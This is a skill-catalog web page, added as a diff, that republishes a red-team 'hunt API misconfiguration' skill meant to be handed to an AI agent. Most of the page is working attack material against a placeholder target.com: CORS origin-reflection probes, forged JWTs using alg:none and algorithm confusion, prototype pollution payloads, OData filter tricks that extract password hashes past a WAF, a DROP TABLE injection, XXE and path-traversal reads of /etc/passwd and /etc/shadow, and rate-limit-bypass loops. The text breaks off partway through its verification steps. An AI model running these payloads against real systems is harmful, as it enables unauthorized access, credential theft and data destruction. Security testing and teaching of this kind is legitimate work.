@@ -1,0 +1,187 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt API security misconfiguration — mass assignment, JWT attacks, prototype pollution, HTTP verb tampering. Mass assignment: send {is_admin:true, role:admin, verified:true} on profile/account/reset endpoints — server bl">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Test: reflected origin + credentials · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Test: reflected origin + credentials</h1>
+<p class="lede">Hunt API security misconfiguration — mass assignment, JWT attacks, prototype pollution, HTTP verb tampering. Mass assignment: send {is_admin:true, role:admin, verified:true} on profile/account/reset endpoints — server bl</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-api-misconfig-9521e1e20b/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-api-misconfig-9521e1e20b-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-api-misconfig/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-api-misconfig/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Hunting API misconfigs, JWT flaws, mass-assignment, prototype pollution.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>ffuf</code>, <code>httpx</code>, <code>jq</code>, <code>kiterunner</code>, <code>python3</code>, <code>shodan</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Test: reflected origin + credentials
+curl --max-time 30 --connect-timeout 10 -s -I -H &quot;Origin: https://evil.com&quot; https://target.com/api/user/me
+# If: Access-Control-Allow-Origin: https://evil.com + Access-Control-Allow-Credentials: true
+# → CRITICAL: attacker reads credentialed responses</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>12. API SECURITY MISCONFIGURATION</h4><h5>Mass Assignment</h5><pre><code class="language-javascript">User.update(req.body)  // body has {&quot;role&quot;: &quot;admin&quot;} → privilege escalation</code></pre><h5>JWT None Algorithm</h5><pre><code class="language-python">header = {&quot;alg&quot;: &quot;none&quot;, &quot;typ&quot;: &quot;JWT&quot;}
+payload = {&quot;sub&quot;: 1, &quot;role&quot;: &quot;admin&quot;}
+token = base64(header) + &quot;.&quot; + base64(payload) + &quot;.&quot;  # no signature</code></pre><h5>JWT RS256 → HS256 Algorithm Confusion</h5><pre><code class="language-python"># Get server&#x27;s public key from /.well-known/jwks.json
+# Sign token with public key as HMAC secret
+token = jwt.encode({&quot;sub&quot;: &quot;admin&quot;, &quot;role&quot;: &quot;admin&quot;}, pub_key, algorithm=&quot;HS256&quot;)
+# Server uses RS256 key as HS256 secret → accepts it</code></pre><h5>Prototype Pollution</h5><pre><code class="language-javascript">// Server-side — Node.js merge without protection
+{&quot;__proto__&quot;: {&quot;admin&quot;: true}}
+{&quot;constructor&quot;: {&quot;prototype&quot;: {&quot;admin&quot;: true}}}
+// URL: ?__proto__[isAdmin]=true&amp;__proto__[role]=superadmin</code></pre><h5>CORS Exploitation</h5><pre><code class="language-bash"># Test: reflected origin + credentials
+curl --max-time 30 --connect-timeout 10 -s -I -H &quot;Origin: https://evil.com&quot; https://target.com/api/user/me
+# If: Access-Control-Allow-Origin: https://evil.com + Access-Control-Allow-Credentials: true
+# → CRITICAL: attacker reads credentialed responses</code></pre><hr><h4>OData $filter / $select / $expand WAF-Blacklist Bypass (2024-2026 surface)</h4><p>OData (Open Data Protocol) is the query layer behind <strong>SharePoint, Microsoft Dynamics 365 / Power Platform, SAP NetWeaver Gateway / Fiori,</strong> and any ASP.NET WebAPI project using <code>Microsoft.AspNetCore.OData</code>. It exposes SQL-shaped query operators (<code>eq</code>, <code>ne</code>, <code>and</code>, <code>or</code>, <code>substringof</code>, <code>startswith</code>, <code>tolower</code>, <code>concat</code>, <code>replace</code>) that look SQL-ish but are NOT SQL — meaning keyword-blacklist WAFs routinely fail open on OData traffic.</p><h5>Attack class 1 — Boolean-logic blind extraction via <code>startswith</code> / <code>substringof</code></h5><pre><code>GET /_api/data/contacts?$filter=startswith(adx_identity_passwordhash,&#x27;a&#x27;)
+GET /_api/data/contacts?$filter=startswith(adx_identity_passwordhash,&#x27;aa&#x27;)</code></pre><p>Iterate prefix character-by-character; cardinality of the response (or <code>@odata.count</code>) is the boolean oracle that confirms the prefix is correct. No SQLi engine needed, no <code>&#x27;</code>/<code>--</code> characters — the WAF sees only legitimate OData keywords. Extracted Microsoft Dynamics 365 / Power Apps Portals <strong>password hashes, names, emails, addresses, financial data</strong> in Dec 2023; Microsoft patched May 2024. (<a href="https://www.stratussecurity.com/post/critical-microsoft-365-vulnerability" target="_blank" rel="noopener noreferrer">Stratus Security writeup</a>, <a href="https://thehackernews.com/2025/01/severe-security-flaws-patched-in.html" target="_blank" rel="noopener noreferrer">The Hacker News coverage Jan 2025</a>)</p><h5>Attack class 2 — <code>$orderby</code> / <code>$select</code> column-disclosure bypass</h5><pre><code>GET /api/data/v9.0/contacts?$orderby=emailaddress1 desc&amp;$select=fullname</code></pre><p><code>$orderby</code> accepts column names the user has no <code>$select</code> permission for, but the engine still sorts on them — the returned order leaks the protected column. Column-level ACLs are enforced on the projection (<code>$select</code>) but NOT on <code>$orderby</code> / <code>$filter</code> — same protected column, different code path. Second Stratus finding in the same Dynamics 365 disclosure; &quot;more dangerous than the first because it directly returned the data&quot; per Stratus.</p><h5>Attack class 3 — <code>$batch</code> multipart/mixed → per-request WAF signatures miss sub-operations</h5><pre><code>POST /odata/$batch  Content-Type: multipart/mixed; boundary=batch_1
+--batch_1
+Content-Type: application/http
+GET Users?$filter=1 eq 1 HTTP/1.1
+--batch_1--</code></pre><p>WAFs that scan only the outer request body (or that don&#x27;t natively parse <code>multipart/mixed</code>) skip every inner operation. ModSecurity refused <code>multipart/mixed</code> historically (<a href="https://github.com/owasp-modsecurity/ModSecurity/issues/3296" target="_blank" rel="noopener noreferrer">Issue #3296</a>); F5 added native batch parsing only in Advanced WAF v16.1 (<a href="https://www.f5.com/company/blog/securing-sap-fiori-http-batched-requests-odata-with-f5-advance" target="_blank" rel="noopener noreferrer">F5 SAP-Fiori advisory</a>). The 2025 WAFFLED paper (<a href="https://arxiv.org/html/2503.10846v1" target="_blank" rel="noopener noreferrer">arXiv 2503.10846</a>) generalises the parsing-discrepancy bypass class across 5 major WAFs.</p><h5>Attack class 4 — Encoded / non-canonical operator → keyword-blacklist bypass</h5><pre><code>GET /api?%24filter=Name%20eq%20&#x27;x&#x27;%20or%201%20eq%201   # URL-encoded $
+GET /api?%2524filter=...                                # double-encoded
+GET /Users(1)/$value                                    # path-segment style</code></pre><p>Mixed-case operators (<code>Eq</code>, <code>EQ</code>) and obscure ones (<code>substringof</code>, <code>tolower</code>, <code>concat</code>, <code>replace</code>) look unlike <code>SELECT</code>/<code>UNION</code> so SQLi-keyword signatures never fire. WAFs that key on the literal string <code>$filter</code> see neither form — but the OData server normalises both before evaluating the predicate. Documented since Kalra Black Hat AD 2012; canonical OData-vs-WAF impedance mismatch. (<a href="https://owasp.org/www-community/Double_Encoding" target="_blank" rel="noopener noreferrer">OWASP Double Encoding</a>)</p><h5>Attack class 5 — OData → real SQLi when library passes filter raw</h5><pre><code>$filter=Name eq &#x27;x&#x27;); DROP TABLE Users--&#x27;</code></pre><p>Only triggers when the OData layer string-concatenates into SQL instead of using LINQ. Documented in <a href="https://github.com/OData/WebApi/issues/2352" target="_blank" rel="noopener noreferrer">OData/WebApi Issue #2352</a>. The XML-deserialisation variant: <strong>CVE-2019-17554</strong> (Apache Olingo OData 4.0.0-4.6.0, XXE via <code>&lt;!DOCTYPE foo [&lt;!ENTITY x SYSTEM &quot;file:///etc/passwd&quot;&gt;]&gt;</code> in <code>application/xml</code> body, CVSS 7.5). DoS variant: <strong>CVE-2018-8269</strong> (Microsoft.Data.OData deep <code>$filter</code> recursion → stack overflow).</p><h5>Bonus — <code>$expand</code> navigation-property IDOR</h5><pre><code>GET /Orders?$expand=Customer($expand=PaymentMethods($expand=Card))</code></pre><p>Authorisation decorators applied to top-level entity sets; the engine joins along navigation properties without re-checking ACL on the joined entity. Same root cause as the 2021 PowerApps Portals 38M-record mass leak (<a href="https://www.upguard.com/breaches/power-apps" target="_blank" rel="noopener noreferrer">UpGuard writeup</a>).</p><h5>Detection heuristics</h5><ul><li>Response headers: <code>OData-Version: 4.0</code> / <code>DataServiceVersion: 3.0</code>; URL paths <code>/_api/</code>, <code>/odata/</code>, <code>/_vti_bin/</code>, <code>/api/data/v9.x/</code>, <code>/sap/opu/odata/</code>.</li><li>Try <code>$metadata</code> → if anonymous, the full schema (entity sets, navigation properties, function imports) is yours.</li><li>Probe each entity set with <code>$filter=1 eq 1</code>, <code>$top=1</code>, <code>$select=*</code>, then <code>$orderby=&lt;column-you-shouldnt-see&gt;</code> for column-level ACL.</li><li>Send the same payload three ways (<code>$filter=</code>, <code>%24filter=</code>, <code>%2524filter=</code>) and through <code>$batch</code> — divergent WAF behaviour confirms the parser-discrepancy bug.</li></ul><hr><h4>NSwag / Swagger / OpenAPI Spec Exposure (2024-2026 surface)</h4><p>NSwag is the Swagger/OpenAPI toolchain for ASP.NET Core. Default routes (<code>/swagger</code>, <code>/swagger/v1/swagger.json</code>, <code>/swagger/index.html</code>) ship enabled in many .NET 6/7/8 projects and developers leave them on in production. The exposed spec discloses every endpoint, HTTP methods, parameter names + types + formats + max-lengths, models, validation rules — a complete attack-map in JSON.</p><h5>Default discovery paths (cross-references <code>web2-recon</code>)</h5><pre><code># NSwag / Swashbuckle (ASP.NET Core)
+/swagger, /swagger/index.html, /swagger/v1/swagger.json, /swagger/v2/swagger.json, /swagger/v3/swagger.json
+/swagger-ui, /swagger-ui/, /swagger-ui.html, /api-docs
+/nswag, /nswag/index.html, /api/swagger, /api/swagger.json, /api/openapi.json
+
+# Generic OpenAPI
+/openapi, /openapi.json, /openapi.yaml, /.well-known/openapi.json
+
+# Java / Spring (Springfox / springdoc)
+/v2/api-docs, /v3/api-docs, /v3/api-docs.yaml, /swagger-resources
+
+# Python (FastAPI / Connexion)
+/docs, /redoc, /openapi.json
+
+# Quarkus
+/q/openapi, /q/swagger-ui
+
+# GraphQL adjacent
+/graphql, /graphiql, /playground, /altair, /voyager</code></pre><p>Tools: <code>kiterunner</code> natively eats OpenAPI; <code>sj</code> (Swagger Jacker), <code>apidetector</code>, <code>XSSwagger</code>.</p><h5>Attack chains</h5><p><strong>A. Spec disclosure → mass IDOR / BOLA.</strong> Spec lists every <code>GET /api/v1/users/{userId}/...</code>. <code>jq &#x27;.paths | keys&#x27; swagger.json</code> → swap <code>{userId}</code> for victim&#x27;s ID via Autorize/<code>ffuf -mc 200</code>. Common case: spec leaks <code>/api/admin/users/{id}/reset-password</code> documented but missing <code>[Authorize(Roles=&quot;Admin&quot;)]</code> on the controller — low-priv ATO.</p><p><strong>B. Spec disclosure → mass-assignment payload construction.</strong> <code>components.schemas.UserUpdateDto</code> enumerates every model field including <code>isAdmin</code>, <code>emailVerified</code>, <code>tenantId</code>, <code>role</code>. Attacker copies the schema verbatim into <code>PATCH /users/me</code> and adds the privileged fields. Server&#x27;s <code>[FromBody]</code> binder accepts them when DTOs aren&#x27;t split into read-vs-write models.</p><p><strong>C. Hidden endpoints.</strong> Specs document <code>/internal/*</code>, <code>/debug/*</code>, <code>/v0/*</code>, <code>/legacy/*</code> routes that no front-end UI references. Reachable but uncovered by WAF rules and often skipped during auth reviews.</p><p><strong>D. Swagger UI configUrl takeover.</strong> Swagger UI loads its config from <code>?configUrl=</code>. If unsanitised, attacker hosts an evil OpenAPI spec, sends victim a link to the <em>legitimate</em> Swagger UI with <code>?configUrl=https://evil/spec.json</code>. Spec routes point back at the legitimate origin so the victim&#x27;s &quot;Try It Out&quot; clicks fire same-origin authenticated requests. (<a href="https://hackerone.com/reports/3124103" target="_blank" rel="noopener noreferrer">HackerOne #3124103 — U.S. DoD Swagger UI Injection, May 2025</a>)</p><h5>Disclosed cases</h5><ul><li><strong>CVE-2018-25031</strong> — Swagger UI ≤ 4.1.2 spec-injection via URL parameter; affects org.webjars:swagger-ui broadly (embedded in Swashbuckle and NSwag bundles).</li><li><strong>Swagger UI DOM XSS (3.14.1 → 3.38.0)</strong> — outdated bundled DOMPurify + remote-spec-load → arbitrary JS in victim browser (<a href="https://blog.vidocsecurity.com/blog/hacking-swagger-ui-from-xss-to-account-takeovers" target="_blank" rel="noopener noreferrer">Vidoc Security Lab writeup</a>, <a href="https://portswigger.net/daily-swig/widespread-swagger-ui-library-vulnerability-leads-to-dom-xss-attacks" target="_blank" rel="noopener noreferrer">PortSwigger Daily Swig</a>). Reported live on PayPal, Atlassian, Microsoft, GitLab, Yahoo.</li><li><strong>HackerOne #3124103</strong> — U.S. Department of Defense, Swagger UI Injection (May 2025).</li><li><strong>HackerOne #2534300</strong> — Ionity GmbH, HTML injection in Swagger UI.</li><li><strong>HackerOne #1656650</strong> — Reflected XSS via Swagger UI <code>url=</code> parameter.</li><li><strong>CloudSEK threat-intel (2024)</strong> — actors abuse exposed <code>swagger-ui</code> to invoke a verified-business WhatsApp send-message endpoint, impersonating the company to its customers. 6,000+ exposed Swagger UI instances on Shodan at time of writing. (<a href="https://www.cloudsek.com/threatintelligence/threat-actors-use-exposed-swagger-ui-to-misuse-a-companys-endpoints-and-target-customers" target="_blank" rel="noopener noreferrer">CloudSEK report</a>)</li><li><strong>CVE-2023-38337</strong> — <code>rswag</code> (Ruby Swagger toolchain) directory traversal — reminder that the spec endpoint is itself an attack surface.</li></ul><h5>Detection checklist</h5><ol><li>httpx-probe every path above across the full subdomain set; flag 200 with <code>Content-Type: application/json</code> AND body matching <code>&quot;swagger&quot;</code> or <code>&quot;openapi&quot;</code>.</li><li>For every hit: <code>jq &#x27;.paths | keys&#x27; swagger.json</code> → feed to kiterunner / Autorize.</li><li><code>jq &#x27;.components.schemas&#x27; swagger.json</code> → mass-assignment field candidates.</li><li>Banner the Swagger UI HTML for version string; map to the CVE-2018-25031 / DOM-XSS table.</li><li>Test <code>?configUrl=</code> and <code>?url=</code> parameter handling on every Swagger UI hit.</li></ol><h4>Shadow API Discovery</h4><p>Shadow APIs are undocumented, forgotten, or decommissioned API endpoints that remain accessible. They often lack authentication, rate limiting, or security reviews.</p><h5>Discovery methods:</h5><p><strong>A. Common shadow API paths</strong></p><pre><code class="language-bash"># Probe commonly forgotten endpoints:
+for path in \
+  /api/swagger.json /api/v1/docs /api/v2/docs /api/v3/docs \
+  /graphql /graphiql /playground /altair /voyager \
+  /internal /internal/api /internal/health /internal/debug \
+  /debug /debug/api /debug/health /debug/pprof \
+  /api/health /api/status /api/ping /api/version \
+  /api/v0 /api/legacy /api/old /api/beta /api/dev /api/test \
+  /api/admin /api/internal /api/partner /api/vendor \
+  /.env /.env.example /config.json /settings.json /configuration \
+  /api/.env /api/config /api/settings \
+  /actuator /actuator/health /actuator/info /actuator/env \
+  /api-docs /api-docs.json /api-docs.yaml \
+  /openapi.json /openapi.yaml; do
+  code=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; &quot;https://target.com$path&quot;)
+  [[ &quot;$code&quot; != &quot;404&quot; &amp;&amp; &quot;$code&quot; != &quot;000&quot; ]] &amp;&amp; echo &quot;$code $path&quot;
+done</code></pre><p><strong>B. Version enumeration (version-gap discovery)</strong></p><pre><code class="language-bash"># The current app uses /api/v2 — test v1, v3, v4, v0:
+for v in v0 v1 v2 v3 v4 v5 beta dev staging; do
+  curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code} &quot; &quot;https://target.com/api/$v/users&quot;
+  echo &quot;/api/$v/users&quot;
+done</code></pre><p><strong>C. HTTP method enumeration on discovered endpoints</strong></p><pre><code class="language-bash"># For each discovered path, test all HTTP methods:
+curl --max-time 30 --connect-timeout 10 -X OPTIONS -s -D- &quot;https://target.com/api/some-endpoint&quot; 2&gt;/dev/null | grep -i allow
+# Also test: PATCH, PUT, POST, DELETE, CONNECT, TRACE, HEAD</code></pre><p><strong>D. GraphQL introspection as shadow API discovery</strong></p><pre><code class="language-bash"># Even if /graphql is known, its schema may reveal undocumented mutations/fields:
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://target.com/graphql&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;query&quot;:&quot;query { __schema { types { name fields { name } } } }&quot;}&#x27; \
+  | python3 -c &quot;import sys,json; d=json.load(sys.stdin); print(&#x27;\n&#x27;.join(t[&#x27;name&#x27;] for t in d.get(&#x27;data&#x27;,{}).get(&#x27;__schema&#x27;,{}).get(&#x27;types&#x27;,[]) if not t[&#x27;name&#x27;].startswith(&#x27;__&#x27;)))&quot; \
+  | grep -iE &quot;admin|internal|debug|test|secret|token|key|migrate|backup|reset|bypass|override|dev|beta&quot;</code></pre><h5>Attack chains:</h5><ul><li>Shadow API + no auth = all endpoints accessible without authentication</li><li>Shadow API + weaker auth = IDOR / privilege escalation via undocumented parameters</li><li>Shadow API + debug mode = stack traces, source maps, connection strings</li><li>GraphQL shadow field = mutation that resets user passwords or escalates privileges</li></ul><h4>Rate Limit Bypass via Aliases</h4><p>Rate limiting is meaningless if a single request can carry N logical operations. Three proven bypasses:</p><h5>A. HTTP/2 Stream Multiplexing</h5><pre><code class="language-bash"># Open single HTTP/2 connection, send N requests on N streams in one TCP write.
+# Server&#x27;s rate limiter counts per-TCP-connection, not per-stream — all N pass.
+curl --max-time 30 --connect-timeout 10 --http2 -s --parallel --parallel-max 30 \
+  -H &quot;Cookie: session=xxx&quot; \
+  -w &quot;%{http_code}\n&quot; -o /dev/null \
+  &quot;https://target.com/api/endpoint?param={1..30}&quot;</code></pre><h5>B. Batch Operation Abuse</h5><p>Many APIs support batch operations that accept arrays:</p><pre><code class="language-bash"># Instead of 1 item per request (rate-limited at 10/min), batch 100 items in 1 request:
+curl --max-time 30 --connect-timeout 10 -X POST &quot;https://target.com/api/users/batch&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;users&quot;: [{&quot;email&quot;: &quot;user1@test.com&quot;}, {&quot;email&quot;: &quot;user2@test.com&quot;}, ...]}&#x27;
+# If batch endpoint uses a separate rate limit or no limit → bypass</code></pre><h5>C. API Key Rotation</h5><pre><code class="language-bash"># Register multiple API keys / accounts, rotate across them:
+for key in &quot;key1&quot; &quot;key2&quot; &quot;key3&quot; &quot;key4&quot; &quot;key5&quot;; do
+  curl --max-time 30 --connect-timeout 10 -s -H &quot;X-API-Key: ***&quot; &quot;https://target.com/api/resource&quot;
+done
+# For JWT-based APIs, request multiple short-lived tokens from different sessions</code></pre><h5>D. X-Forwarded-For IP rotation</h5><pre><code class="language-bash"># If rate limiter keys on client IP from X-Forwarded-For:
+for ip in $(seq 1 50); do
+  curl --max-time 30 --connect-timeout 10 -s -H &quot;X-Forwarded-For: 10.0.0.$ip&quot; &quot;https://target.com/api/resource&quot; &amp;
+done
+wait</code></pre><h5>E. GraphQL alias-based batching (N operations in 1 request)</h5><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -X POST &quot;https://target.com/graphql&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;query&quot;:&quot;query { &#x27;&quot;$(for i in $(seq 1 100); do echo -n &quot;a$i: user(id:$i) { email } &quot;; done)&quot;&#x27; }&quot;}&#x27;
+# 100 data-fetch operations in a single request bypasses per-request rate limits</code></pre><h4>API Parameter Pollution</h4><p>Injecting duplicate, conflicting, or unexpected parameters to bypass validation or alter behavior.</p><h5>A. HTTP Parameter Pollution (HPP)</h5><pre><code class="language-bash"># Duplicate params — server may accept first, last, or concatenate:
+curl --max-time 30 --connect-timeout 10 &quot;https://target.com/api/users?id=1&amp;id=2&amp;id=3&quot;
+curl --max-time 30 --connect-timeout 10 &quot;https://target.com/api/users?id=1&amp;id=2&amp;role=user&amp;role=admin&quot;
+# Test different separators:
+curl --max-time 30 --connect-timeout 10 &quot;https://target.com/api/users?id=1&amp;id=2&quot;  # standard
+curl --max-time 30 --connect-timeout 10 &quot;https://target.com/api/users?id[]=1&amp;id[]=2&quot;  # PHP array syntax
+curl --max-time 30 --connect-timeout 10 &quot;https://target.com/api/users[?id=1,2]&quot;  # Rails array</code></pre><h5>B. JSON Parameter Pollution</h5><pre><code class="language-bash"># Duplicate keys in JSON — server may use last value:
+curl --max-time 30 --connect-timeout 10 -X PUT &quot;https://target.com/api/user/profile&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;email&quot;:&quot;victim@company.com&quot;,&quot;email&quot;:&quot;attacker@evil.com&quot;,&quot;role&quot;:&quot;user&quot;,&quot;role&quot;:&quot;admin&quot;}&#x27;
+
+# Nested parameter injection:
+curl --max-time 30 --connect-timeout 10 -X PUT &quot;https://target.com/api/user/profile&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;name&quot;:&quot;test&quot;,&quot;settings&quot;:{&quot;role&quot;:&quot;admin&quot;},&quot;role&quot;:&quot;admin&quot;}&#x27;</code></pre><h5>C. HTTP Method Override</h5><pre><code class="language-bash"># Bypass method-level ACLs by overriding:
+curl --max-time 30 --connect-timeout 10 -X GET &quot;https://target.com/api/admin/users&quot; \
+  -H &quot;X-HTTP-Method: DELETE&quot; \
+  -H &quot;X-HTTP-Method-Override: DELETE&quot; \
+  -H &quot;X-Method-Override: DELETE&quot;
+
+# POST with overridden method:
+curl --max-time 30 --connect-timeout 10 -X POST &quot;https://target.com/api/admin/users&quot; \
+  -H &quot;X-HTTP-Method-Override: DELETE&quot;</code></pre><h5>D. Content-Type Confusion</h5><pre><code class="language-bash"># Send JSON payload with URL-encoded Content-Type:
+curl --max-time 30 --connect-timeout 10 -X POST &quot;https://target.com/api/user/update&quot; \
+  -H &quot;Content-Type: application/x-www-form-urlencoded&quot; \
+  -d &#x27;{&quot;role&quot;:&quot;admin&quot;,&quot;is_admin&quot;:true}&#x27;
+# Some parsers accept JSON content from form-urlencoded type
+
+# XML injection via alternative Content-Type:
+curl --max-time 30 --connect-timeout 10 -X POST &quot;https://target.com/api/user/update&quot; \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d &#x27;&lt;user&gt;&lt;role&gt;admin&lt;/role&gt;&lt;is_admin&gt;true&lt;/is_admin&gt;&lt;/user&gt;&#x27;</code></pre><h5>E. Path traversal via parameter pollution</h5><pre><code class="language-bash"># API that constructs file paths from user parameters:
+curl --max-time 30 --connect-timeout 10 &quot;https://target.com/api/export?format=pdf&amp;format=../../etc/passwd&quot;
+curl --max-time 30 --connect-timeout 10 &quot;https://target.com/api/template?name=report&amp;name=../../../etc/shadow&quot;</code></pre><h5>Detection script:</h5><pre><code class="language-bash"># Quick pollution probe across discovered endpoints:
+for endpoint in /api/users /api/profile /api/admin /api/v2/users; do
+  for pollute in \
+    &quot;?id=1&amp;id=2&quot; \
+    &quot;?role=user&amp;role=admin&quot; \
+    &quot;?email=victim@test.com&amp;email=attacker@evil.com&quot;; do
+    resp1=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; &quot;https://target.com$endpoint$pollute&quot;)
+    resp2=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; &quot;https://target.com$endpoint$(echo $pollute | cut -d&#x27;&amp;&#x27; -f1)&quot;)
+    [[ &quot;$resp1&quot; != &quot;$resp2&quot; ]] &amp;&amp; echo &quot;POLLUTION SENSITIVE: $endpoint $pollute → $resp1 vs single → $resp2&quot;
+  done
+done</code></pre><hr><h4>Pitfalls</h4><ul><li><strong>Mass assignment without side effects</strong> — sending <code>{is_admin:true}</code> and getting 200 doesn&#x27;t prove the field was applied. Verify by reading back the profile and confirming the escalated value persists.</li><li><strong>JWT alg:none only on test servers</strong> — many production JWKS endpoints enforce algorithm validation. Test with the actual production token endpoint, not localhost.</li><li><strong>Prototype pollution without a sink</strong> — polluting <code>__proto__</code> proves nothing unless you can reach a gadget (RCE sink, XSS sink, or auth bypass via polluted comparison). Map the pollution to a specific exploitable side effect.</li><li><strong>HTTP verb tampering on read-only endpoints</strong> — bypassing CSRF via GET on a read endpoint is not exploitable. Need a state-changing action (POST/PUT/DELETE) that accepts GET.</li><li><strong>CORS confusion</strong> — <code>Access-Control-Allow-Origin: *</code> without credentials is NOT exploitable. Only origin-reflection + credentials matters.</li><li><strong>Rate limit bypass via header aliases</strong> — <code>X-Forwarded-For: 127.0.0.1</code> may bypass rate limits but also bypass geo-restrictions and IP-based auth. Test both outcomes.</li><li><strong>Shadow APIs on different port/base path</strong> — the production API at <code>/api/v2/</code> may be guarded while <code>/api/</code> on the same host isn&#x27;t. Always probe for legacy/unversioned paths.</li><li><strong>PDO emulated prepares crash != RCE</strong> — a 502 on malformed multibyte input confirms emulated prepares but not exploitability. Need a full deserialization/injection chain.</li></ul><hr><h4>Verification</h4><p>Run this self-test to confirm API misconfig hunting readiness:</p><ol><li><strong>Mass assignment probe</strong> — test a basic field injection:<br>```bash<br>curl --max-time 30 --connect-timeout 10 -s -X PATCH &quot;https://httpbin.org/patch&quot; -H &quot;Content-Type: application/json&quot; -d &#x27;{&quot;role&quot;:&quot;admin&quot;,&quot;is_admin&quot;:true}&#x27; | python3 -m json.tool 2&gt;/dev/null | head -10 || echo &quot;(httpbin may be down, syntax is correct)&quot;<br>```</li><li><strong>JWT alg:none test</strong> — verify JWT manipulation tooling:<br>```bash<br>python3 -c &quot;<br>import base64,json<br>header=base64.urlsafe_b64encode(json.dumps({&#x27;alg&#x27;:&#x27;none&#x27;,&#x27;typ&#x27;:&#x27;JWT&#x27;}).encode()).rstrip(b&#x27;=&#x27;).decode()<br>payload=base64.urlsafe_b64encode(json.dumps({&#x27;sub&#x27;:1,&#x27;role&#x27;:&#x27;admin&#x27;}).encode()).rstrip(b&#x27;=&#x27;).decode()<br>token=f&#x27;{header}.{payload}.&#x27;<br>print(f&#x27;Generated alg=none token ({len(token)} chars)&#x27;)<br>&quot; &amp;&amp; echo &quot;PASS: Python3 JWT generation works&quot; || echo &quot;FAIL: Python3 unavailable&quot;<br>```</li><li><strong>Prototype pollution probe</strong> — verify JSON parsing handles <strong>proto</strong>:<br>```bash<br>python3 -c &quot;<br>import json<br>payload=&#x27;{&quot;<strong>proto</strong>&quot;:{&quot;isAdmin&quot;:true},&quot;user&quot;:&quot;test&quot;}&#x27;<br>d=json.loads(payload)<br>print(&#x27;PASS: <strong>proto</strong> key parsed&#x27; if &#x27;<strong>proto</strong>&#x27; in d else &#x27;FAIL&#x27;)<br>&quot; 2&gt;/dev/null || echo &quot;FAIL&quot;<br>```</li><li><strong>HTTP verb tampering</strong> — confirm OPTIONS reveals allowed methods:<br>```bash<br>curl --max-time 30 --connect-timeout 10 -s -X OPTIONS &quot;https://httpbin.org/post&quot; -D - -o /dev/null 2&gt;/dev/null | grep -i &quot;allow:&quot; &amp;&amp; echo &quot;PASS: OPTIONS probe works&quot; || echo &quot;(httpbin may be 